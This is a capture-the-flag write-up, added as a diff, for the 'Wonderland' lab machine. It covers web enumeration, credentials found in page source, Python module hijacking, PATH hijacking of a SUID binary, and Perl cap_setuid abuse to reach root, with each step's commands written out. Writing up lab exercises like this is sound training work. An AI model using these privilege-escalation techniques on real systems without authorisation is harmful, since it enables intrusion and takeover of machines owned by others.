@@ -1,0 +1,202 @@
+
+## 1. Reconnaissance and enumeration
+
+Started with directory enumeration using Gobuster:
+
+```bash
+gobuster dir -u http://TARGET_IP/ -w /usr/share/wordlists/dirb/common.txt
+```
+
+Discovered interesting paths, including `/r/`.
+
+Continued enumeration:
+
+```bash
+gobuster dir -u http://TARGET_IP/r/ -w /usr/share/wordlists/dirb/common.txt
+```
+
+Following the discovered directory structure led to:
+
+```text
+/r/a/b/b/i/t/
+```
+
+Inspecting the page source revealed hidden credentials:
+
+```text
+alice:HowDothTheLittleCrocodileImproveHisShiningTail
+```
+
+## 2. Initial access — Alice
+
+Connected through SSH:
+
+```bash
+ssh alice@TARGET_IP
+```
+
+Used the credentials recovered from the HTML source.
+
+After gaining access, enumerated Alice's home directory and discovered:
+
+```text
+walrus_and_the_carpenter.py
+```
+
+The Python script imported the `random` module and was executable through a sudo command as the Rabbit user.
+
+## 3. Lateral movement — Alice to Rabbit
+
+The script's directory was included in Python's module search path.
+
+Created a malicious `random.py` in Alice's home directory:
+
+```python
+import os
+os.system("/bin/bash")
+```
+
+Executed the original script as Rabbit:
+
+```bash
+sudo -u rabbit /usr/bin/python3.6 /home/alice/walrus_and_the_carpenter.py
+```
+
+Python imported the malicious local module instead of the standard library module, resulting in a Rabbit shell.
+
+**Technique:** Python module hijacking.
+
+## 4. Lateral movement — Rabbit to Hatter
+
+Enumerated files in Rabbit's home directory and discovered:
+
+```text
+/home/rabbit/teaParty
+```
+
+The binary had SUID and SGID permissions:
+
+```text
+-rwsr-sr-x 1 root root ... teaParty
+```
+
+Examining its strings revealed that it invoked `date` without an absolute path.
+
+This presented an opportunity for PATH hijacking.
+
+Created a fake `date` executable in `/tmp`:
+
+```bash
+cd /tmp
+
+printf '#!/bin/bash\n/bin/bash -p\n' > date
+
+chmod +x date
+export PATH=/tmp:$PATH
+```
+
+Executed the SUID binary:
+
+```bash
+/home/rabbit/teaParty
+```
+
+The binary executed the fake `date` script, spawning a privileged Bash shell.
+
+This provided access as Hatter.
+
+## 5. Hatter credentials and enumeration
+
+Found a password file:
+
+```bash
+cat /home/hatter/password.txt
+```
+
+It contained:
+
+```text
+WhyIsARavenLikeAWritingDesk?
+```
+
+Used the credentials to establish a proper Hatter SSH session.
+
+Enumerated Linux capabilities:
+
+```bash
+getcap -r / 2>/dev/null
+```
+
+Found:
+
+```text
+/usr/bin/perl5.26.1 = cap_setuid+ep
+/usr/bin/perl = cap_setuid+ep
+```
+
+Initially, the Perl binaries were not executable from the Rabbit-group Hatter shell.
+
+After reconnecting as Hatter through SSH, the primary group became `hatter`, allowing execution of the capability-bearing Perl binary.
+
+## 6. Privilege escalation — Hatter to Root
+
+Verified the capability:
+
+```bash
+getcap /usr/bin/perl
+```
+
+Output:
+
+```text
+/usr/bin/perl = cap_setuid+ep
+```
+
+Used Perl's `setuid()` function to change the process UID to 0:
+
+```bash
+/usr/bin/perl -e 'use POSIX qw(setuid); setuid(0); exec "/bin/bash";'
+```
+
+Verified root privileges:
+
+```bash
+id
+whoami
+```
+
+Output confirmed:
+
+```text
+uid=0(root) gid=1003(hatter) groups=1003(hatter)
+```
+
+The UID of 0 confirmed successful root access, even though the group remained Hatter.
+
+## 7. Flag locations
+
+Located the flag files using:
+
+```bash
+find / -type f \( -name "root.txt" -o -name "user.txt" \) 2>/dev/null
+```
+
+Discovered:
+
+```text
+/home/alice/root.txt
+/root/user.txt
+```
+
+Read the files using:
+
+```bash
+cat /home/alice/root.txt
+cat /root/user.txt
+```
+
+
+## Conclusion
+
+The Wonderland machine demonstrated how multiple small security weaknesses can be chained together to achieve complete system compromise.
+The most important lessons were to inspect source code, understand Linux permissions and capabilities, and investigate how privileged programs execute external commands.
